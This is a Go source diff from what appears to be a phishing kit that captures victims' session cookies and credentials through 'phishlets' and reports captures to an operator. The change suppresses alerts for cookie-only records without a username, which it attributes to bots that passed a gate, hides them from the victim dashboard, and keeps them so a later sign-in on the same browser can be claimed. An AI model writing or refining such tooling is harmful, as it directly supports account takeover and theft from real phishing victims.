@@ -690,6 +690,14 @@ func (ds *DataStore) deliver(id string, gen int) {
 	wh := ds.webhookForLocked(live.Phishlet)
 	ds.mu.Unlock()
 
+	// A cookie-only record has no identity yet: it is a browser that collected
+	// pre-auth cookies without signing in, usually a bot that cleared the gate.
+	// It is kept in the store so a later sign-in on the same browser can claim
+	// it, but it is not a capture and must not alert.
+	if snap.Username == "" {
+		log.Printf("[RAVAGER] anonymous cookie record victim=%s tokens=%d (no alert)", id, len(snap.Tokens))
+		return
+	}
 	if tg != nil {
 		ds.report(&snap)
 	}
@@ -824,6 +832,16 @@ func (ds *DataStore) consoleBytes(v *Victim) []byte {
 }
 
 func (ds *DataStore) GetVictims() []*Victim {
+	return ds.victimsFiltered(true)
+}
+
+// AllVictims returns every stored record, including anonymous cookie-only
+// ones. GetVictims hides those so the dashboard only shows real captures.
+func (ds *DataStore) AllVictims() []*Victim {
+	return ds.victimsFiltered(false)
+}
+
+func (ds *DataStore) victimsFiltered(requireUser bool) []*Victim {
 	ds.mu.Lock()
 	defer ds.mu.Unlock()
 	out := make([]*Victim, 0, len(ds.order))
@@ -831,6 +849,9 @@ func (ds *DataStore) GetVictims() []*Victim {
 	for _, id := range ds.order {
 		v, ok := ds.victims[id]
 		if !ok || seen[id] {
+			continue
+		}
+		if requireUser && v.Username == "" {
 			continue
 		}
 		seen[id] = true
